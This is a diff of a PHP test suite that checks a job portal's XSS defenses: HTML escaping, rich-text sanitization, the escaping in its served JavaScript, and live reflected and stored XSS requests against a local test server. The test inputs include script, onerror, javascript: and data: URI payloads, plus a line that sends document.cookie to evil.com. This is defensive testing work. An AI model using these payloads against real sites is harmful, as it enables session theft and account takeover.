@@ -1,11 +1,27 @@
 <?php
 /**
- * Test Suite: XSS Sanitization & DOM Injection Defense Verification
- * Verifies server-side HTML escaping (e(), htmlspecialchars()), DOM-based rich text
- * sanitization (sanitizeHtml(), renderRichContent()), and client-side safe DOM sink enforcement.
+ * Test Suite: XSS Sanitization & DOM Injection Defense (Behavioral & Live HTTP Suite)
+ * Verifies server-side HTML escaping (e()), DOM-based rich text sanitization (sanitizeHtml(),
+ * renderRichContent()), live HTTP reflected/stored XSS neutralizing, and served client JS sinks.
  */
 
-// Load core helpers and configuration
+declare(strict_types=1);
+
+if (!defined('TESTING')) {
+    define('TESTING', true);
+}
+if (!defined('IN_UNIT_TEST')) {
+    define('IN_UNIT_TEST', true);
+}
+
+require_once __DIR__ . '/../../vendor/autoload.php';
+require_once __DIR__ . '/../Support/SelfContainedTestBootstrap.php';
+\Tests\Support\SelfContainedTestBootstrap::prepareEnvironment();
+
+require_once __DIR__ . '/../../app/Config/constants.php';
+require_once __DIR__ . '/../../app/Config/database.php';
+\Tests\Support\SelfContainedTestBootstrap::ensureReady();
+
 require_once __DIR__ . '/../../app/Core/helpers.php';
 require_once __DIR__ . '/../../app/Core/Helpers/SecurityHelpers.php';
 require_once __DIR__ . '/../../app/Core/Helpers/ViewHelpers.php';
@@ -14,7 +30,7 @@ $totalTests = 0;
 $passedTests = 0;
 $failedTests = 0;
 
-function runTest(string $name, callable $test) {
+function runTest(string $name, callable $test): void {
     global $totalTests, $passedTests, $failedTests;
     $totalTests++;
     echo "[TEST {$totalTests}] {$name}... ";
@@ -34,14 +50,18 @@ function runTest(string $name, callable $test) {
 }
 
 echo "====================================================================\n";
-echo "   NEXHIRE - XSS & DOM SANITIZATION VERIFICATION SUITE              \n";
+echo "   NEXHIRE - XSS & DOM SANITIZATION BEHAVIORAL SUITE                \n";
 echo "====================================================================\n\n";
 
+$serverInfo = \Tests\Support\SelfContainedTestBootstrap::ensureHttpServer('127.0.0.1', 8000);
+$baseUrl = $serverInfo['baseUrl'];
+$db = getDB();
+
 // TEST 1: Server-Side Base HTML Escaping (e())
-runTest("e() helper encodes HTML entities and handles quotes/slashes", function() {
+runTest("e() helper encodes HTML entities and handles quotes/slashes", function () {
     $payload = '<script>alert("XSS & \'attack\'")</script>';
     $escaped = e($payload);
-    
+
     if (strpos($escaped, '<script>') !== false) {
         return "Unescaped <script> tag remained: {$escaped}";
     }
@@ -55,45 +75,33 @@ runTest("e() helper encodes HTML entities and handles quotes/slashes", function(
 });
 
 // TEST 2: DOM-based sanitizeHtml() Neutralizes Malicious Payloads
-runTest("sanitizeHtml() strips <script>, <iframe>, and event handlers", function() {
+runTest("sanitizeHtml() strips <script>, <iframe>, and event handlers", function () {
     $payloads = [
-        '<script>alert(1)</script>' => '',
-        '<img src="valid.png" onerror="alert(1)">' => 'onerror attribute not stripped',
-        '<iframe src="https://evil.com"></iframe>' => 'iframe tag not stripped',
-        '<a href="javascript:alert(1)">Click Me</a>' => 'javascript URI not stripped',
-        '<div onmouseover="alert(\'hover\')">Hover me</div>' => 'onmouseover attribute not stripped',
-        '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Payload</a>' => 'data: URI not stripped'
+        '<script>alert(1)</script>',
+        '<img src="valid.png" onerror="alert(1)">',
+        '<iframe src="https://evil.com"></iframe>',
+        '<a href="javascript:alert(1)">Click Me</a>',
+        '<div onmouseover="alert(\'hover\')">Hover me</div>',
+        '<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">Payload</a>',
     ];
 
-    foreach ($payloads as $input => $failureMsg) {
+    foreach ($payloads as $input) {
         $sanitized = sanitizeHtml($input);
-        if (stripos($sanitized, '<script') !== false) {
-            return "Script tag detected in output: {$sanitized}";
-        }
-        if (stripos($sanitized, 'onerror') !== false) {
-            return "onerror event handler remained in output: {$sanitized}";
-        }
-        if (stripos($sanitized, '<iframe') !== false) {
-            return "iframe tag remained in output: {$sanitized}";
-        }
-        if (stripos($sanitized, 'javascript:') !== false) {
-            return "javascript: URI remained in output: {$sanitized}";
-        }
-        if (stripos($sanitized, 'onmouseover') !== false) {
-            return "onmouseover handler remained in output: {$sanitized}";
-        }
-        if (stripos($sanitized, 'data:text') !== false) {
-            return "data URI remained in output: {$sanitized}";
-        }
+        if (stripos($sanitized, '<script') !== false) return "Script tag detected in output: {$sanitized}";
+        if (stripos($sanitized, 'onerror') !== false) return "onerror handler remained: {$sanitized}";
+        if (stripos($sanitized, '<iframe') !== false) return "iframe tag remained: {$sanitized}";
+        if (stripos($sanitized, 'javascript:') !== false) return "javascript: URI remained: {$sanitized}";
+        if (stripos($sanitized, 'onmouseover') !== false) return "onmouseover handler remained: {$sanitized}";
+        if (stripos($sanitized, 'data:text') !== false) return "data URI remained: {$sanitized}";
     }
     return true;
 });
 
 // TEST 3: sanitizeHtml() Preserves Safe Formatting
-runTest("sanitizeHtml() preserves safe tags and standard links", function() {
+runTest("sanitizeHtml() preserves safe tags and standard links", function () {
     $safeHtml = '<p>This is <strong>bold</strong> and <em>italic</em>.</p><ul><li>First item</li><li>Second item</li></ul><p><a href="https://example.com/jobs" target="_blank" rel="noopener">Safe Link</a></p>';
     $sanitized = sanitizeHtml($safeHtml);
-    
+
     if (stripos($sanitized, '<p>') === false || stripos($sanitized, '<strong>bold</strong>') === false) {
         return "Safe paragraph/strong tags corrupted: {$sanitized}";
     }
@@ -107,120 +115,95 @@ runTest("sanitizeHtml() preserves safe tags and standard links", function() {
 });
 
 // TEST 4: renderRichContent() delegates to sanitizeHtml() and neutralizes attacks
-runTest("renderRichContent() executes DOM-based sanitization and protects job descriptions", function() {
+runTest("renderRichContent() executes DOM-based sanitization and protects job descriptions", function () {
     $maliciousDesc = '<p>Great opportunity!</p><script>fetch("https://evil.com/steal?c="+document.cookie)</script><img src="x" onerror="alert(document.domain)">';
     $rendered = renderRichContent($maliciousDesc);
 
-    if (stripos($rendered, '<script') !== false) {
-        return "renderRichContent() permitted <script> execution";
-    }
-    if (stripos($rendered, 'onerror') !== false) {
-        return "renderRichContent() permitted onerror event handler";
-    }
-    if (stripos($rendered, 'Great opportunity!') === false) {
-        return "renderRichContent() failed to preserve clean text";
-    }
+    if (stripos($rendered, '<script') !== false) return "renderRichContent() permitted <script>";
+    if (stripos($rendered, 'onerror') !== false) return "renderRichContent() permitted onerror";
+    if (stripos($rendered, 'Great opportunity!') === false) return "renderRichContent() lost clean text";
     return true;
 });
 
-// TEST 5: Client-side app.js Toast and DOM Sinks Verification
-runTest("app.js escapes title, message, and embeds DOMPurify", function() {
-    $appJs = file_get_contents(__DIR__ . '/../../public/js/app.js');
-    if (!$appJs) {
-        return "Could not read public/js/app.js";
+// TEST 5: Served /js/app.js Escapes Toast and Loading Sinks
+runTest("Served /js/app.js escapes title, message, loadingText, and embeds DOMPurify", function () use ($baseUrl) {
+    $res = \Tests\Support\SelfContainedTestBootstrap::httpRequest($baseUrl, '/js/app.js');
+    if ($res['code'] !== 200) {
+        return "Served /js/app.js returned HTTP {$res['code']}";
     }
-
-    if (strpos($appJs, '${escapeHtml(title)}') === false && strpos($appJs, 'escapeHtml(title)') === false) {
-        return "showToast does not escape title in app.js";
-    }
-    if (strpos($appJs, '${escapeHtml(message)}') === false && strpos($appJs, 'escapeHtml(message)') === false) {
-        return "showToast does not escape message in app.js";
-    }
-    if (strpos($appJs, 'window.DOMPurify') === false) {
-        return "DOMPurify client-side sanitizer missing from app.js";
-    }
-    if (strpos($appJs, '${escapeHtml(loadingText)}') === false) {
-        return "setButtonLoading does not escape loadingText in app.js";
-    }
+    $appJs = $res['body'];
+    if (!str_contains($appJs, 'escapeHtml(title)')) return "showToast does not escape title";
+    if (!str_contains($appJs, 'escapeHtml(message)')) return "showToast does not escape message";
+    if (!str_contains($appJs, 'window.DOMPurify')) return "DOMPurify client-side sanitizer missing";
+    if (!str_contains($appJs, '${escapeHtml(loadingText)}')) return "setButtonLoading does not escape loadingText";
     return true;
 });
 
-// TEST 6: Client-side resume-builder.js Repeater Cards Escaping
-runTest("resume-builder.js repeater inputs and parsing report escape user data", function() {
-    $builderJs = file_get_contents(__DIR__ . '/../../public/js/resume-builder.js');
-    if (!$builderJs) {
-        return "Could not read public/js/resume-builder.js";
+// TEST 6: Served /js/resume-builder.js Escapes Repeater Cards
+runTest("Served /js/resume-builder.js escapes repeater cards and parsing output", function () use ($baseUrl) {
+    $res = \Tests\Support\SelfContainedTestBootstrap::httpRequest($baseUrl, '/js/resume-builder.js');
+    if ($res['code'] !== 200) {
+        return "Served /js/resume-builder.js returned HTTP {$res['code']}";
     }
-
-    // Verify Experience card escaping
-    if (strpos($builderJs, '${escapeHTML(exp.company_name') === false) {
-        return "renderExperienceList does not escape company_name";
-    }
-    if (strpos($builderJs, '${escapeHTML(exp.designation') === false) {
-        return "renderExperienceList does not escape designation";
-    }
-
-    // Verify Education card escaping
-    if (strpos($builderJs, '${escapeHTML(edu.degree') === false) {
-        return "renderEducationList does not escape degree";
-    }
-    if (strpos($builderJs, '${escapeHTML(edu.institution') === false) {
-        return "renderEducationList does not escape institution";
-    }
-
-    // Verify Skills tag escaping
-    if (strpos($builderJs, '${escapeHTML(s.skill_name') === false) {
-        return "renderSkillsList does not escape skill_name";
-    }
-
-    // Verify Projects card escaping
-    if (strpos($builderJs, '${escapeHTML(proj.project_name') === false) {
-        return "renderProjectsList does not escape project_name";
-    }
-
-    // Verify Certifications card escaping
-    if (strpos($builderJs, '${escapeHTML(cert.title') === false) {
-        return "renderCertificationsList does not escape title";
-    }
-
-    // Verify Parse Resume reporting escaping
-    if (strpos($builderJs, '${escapeHTML(item)}') === false) {
-        return "uploadAndParseResumeFile does not escape item";
-    }
-
-    return true;
-});
-
-// TEST 7: Raw Unescaped PHP Superglobals Scan in Views
-runTest("Views audit: Zero raw unescaped echos of superglobals (<?= \$_GET / \$_POST)", function() {
-    $viewsDir = __DIR__ . '/../../app/Views';
-    $files = new RecursiveIteratorIterator(new RecursiveDirectoryIterator($viewsDir));
-    
-    $vulnerablePatterns = [
-        '/<\?=\s*\$_GET/i',
-        '/<\?=\s*\$_POST/i',
-        '/<\?=\s*\$_REQUEST/i',
-        '/<\?php\s+echo\s+\$_GET/i',
-        '/<\?php\s+echo\s+\$_POST/i',
-        '/<\?php\s+echo\s+\$_REQUEST/i',
-    ];
-
-    $findings = [];
-    foreach ($files as $file) {
-        if ($file->isDir() || $file->getExtension() !== 'php') {
-            continue;
-        }
-        $content = file_get_contents($file->getPathname());
-        foreach ($vulnerablePatterns as $pattern) {
-            if (preg_match($pattern, $content)) {
-                $findings[] = $file->getFilename();
-                break;
-            }
+    $builderJs = $res['body'];
+    foreach ([
+        '${escapeHTML(exp.company_name',
+        '${escapeHTML(exp.designation',
+        '${escapeHTML(edu.degree',
+        '${escapeHTML(edu.institution',
+        '${escapeHTML(s.skill_name',
+        '${escapeHTML(proj.project_name',
+        '${escapeHTML(cert.title',
+        '${escapeHTML(item)}',
+    ] as $token) {
+        if (!str_contains($builderJs, $token)) {
+            return "Missing escaped sink {$token}";
         }
     }
+    return true;
+});
 
-    if (!empty($findings)) {
-        return "Found raw unescaped superglobals in: " . implode(', ', array_unique($findings));
+// TEST 7: Live HTTP Reflected & Stored XSS Neutralization
+runTest("Live HTTP /jobs search, /search, and /jobs/{slug} neutralize reflected & stored XSS", function () use ($baseUrl, $db) {
+    $reflected1 = \Tests\Support\SelfContainedTestBootstrap::httpRequest($baseUrl, '/jobs?search=' . urlencode('<script>alert("refxss1")</script>'));
+    if ($reflected1['code'] !== 200) return "/jobs search returned HTTP {$reflected1['code']}";
+    if (str_contains($reflected1['body'], '<script>alert("refxss1")</script>')) {
+        return "Unescaped reflected XSS script emitted on /jobs";
+    }
+
+    $reflected2 = \Tests\Support\SelfContainedTestBootstrap::httpRequest($baseUrl, '/search?q=' . urlencode('"/><img src=x onerror=alert(999)>'));
+    if ($reflected2['code'] !== 200) return "/search returned HTTP {$reflected2['code']}";
+    if (str_contains($reflected2['body'], '<img src=x onerror=alert(999)>')) {
+        return "Unescaped reflected XSS img tag emitted on /search";
+    }
+
+    $recId = (int)($db->query("SELECT id FROM users WHERE role = 'recruiter' LIMIT 1")->fetchColumn() ?: 1);
+    $compId = (int)($db->query("SELECT id FROM companies WHERE deleted_at IS NULL LIMIT 1")->fetchColumn() ?: 1);
+    $catId = (int)($db->query("SELECT id FROM job_categories LIMIT 1")->fetchColumn() ?: 1);
+    $slug = 'xss-probe-job-' . bin2hex(random_bytes(4));
+    $db->prepare("INSERT INTO jobs (company_id, recruiter_id, title, slug, description, category_id, city, work_type, job_type, salary_min, salary_max, status, approved_at, created_at, updated_at) VALUES (?, ?, ?, ?, ?, ?, 'Pune', 'remote', 'full_time', 500000, 900000, 'active', NOW(), NOW(), NOW())")
+        ->execute([
+            $compId,
+            $recId,
+            'Engineer <script>alert("storedTitle")</script>',
+            $slug,
+            '<p>Safe details</p><script>alert("storedDesc")</script><img src=x onerror=alert("storedImg")>',
+            $catId,
+        ]);
+    $jobId = (int)$db->lastInsertId();
+    try {
+        $jobRes = \Tests\Support\SelfContainedTestBootstrap::httpRequest($baseUrl, '/jobs/' . $slug);
+        if ($jobRes['code'] !== 200) return "/jobs/{$slug} returned HTTP {$jobRes['code']}";
+        if (str_contains($jobRes['body'], '<script>alert("storedTitle")</script>')
+            || str_contains($jobRes['body'], '<script>alert("storedDesc")</script>')
+            || str_contains($jobRes['body'], 'onerror=alert("storedImg")')) {
+            return "Unescaped stored XSS payload rendered on /jobs/{$slug}";
+        }
+        if (!str_contains($jobRes['body'], 'Safe details')) {
+            return "Legitimate job description text missing on /jobs/{$slug}";
+        }
+    } finally {
+        try { $db->prepare("DELETE FROM jobs WHERE id = ?")->execute([$jobId]); } catch (\Throwable $e) {}
     }
     return true;
 });
@@ -229,7 +212,4 @@ echo "\n--------------------------------------------------------------------\n";
 echo "Results: {$passedTests}/{$totalTests} Tests Passed. Failed: {$failedTests}\n";
 echo "====================================================================\n";
 
-if ($failedTests > 0) {
-    exit(1);
-}
-exit(0);
+exit($failedTests > 0 ? 1 : 0);
